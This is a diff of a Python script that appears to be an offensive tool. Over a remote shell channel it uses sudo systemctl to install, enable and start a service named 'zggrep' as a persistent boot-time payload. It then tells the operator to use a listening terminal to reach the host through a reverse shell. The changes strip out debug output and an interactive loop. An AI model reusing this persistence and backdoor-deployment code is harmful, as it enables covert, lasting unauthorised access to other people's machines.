@@ -67,45 +67,15 @@ try:
         output += shell.recv(4096).decode("utf-8")     
     print(output)
     
+    # add client connection to run on boot
     shell.send(b"sudo systemctl daemon-reload\n")
-    # TODO delete after testing
-    output = ""
-    while shell.recv_ready():
-        output += shell.recv(4096).decode("utf-8")     
-    print(output)
-    
     shell.send(b"sudo systemctl enable zggrep.service\n")
-    # TODO delete after testing
-    output = ""
-    while shell.recv_ready():
-        output += shell.recv(4096).decode("utf-8")     
-    print(output)
     
-    # TODO test without following lines
+    # run payload
     shell.send(b"sudo systemctl start zggrep.service\n")
-    # TODO delete after testing
-    output = ""
-    while shell.recv_ready():
-        output += shell.recv(4096).decode("utf-8")     
-    print(output)
-    
-    # TODO test without following lines
     shell.send(b"journalctl -u zggrep --no-pager\n")
-    # TODO delete after testing
-    output = ""
-    while shell.recv_ready():
-        output += shell.recv(4096).decode("utf-8")     
-    print(output)
     
-    print("Payload has run, use the listening terminal to access host.")
-    while True:
-        user_input = input("Type 'exit' to close reverse shell: ")
-    
-        if user_input.strip().lower() == 'exit':
-            print("Closing program...")
-            break
-        else:
-            print(f"You typed: {user_input}")
+    print("Payload has run, use the listening terminal to access host. Ending start script.")
     
 finally:
     # close the connection
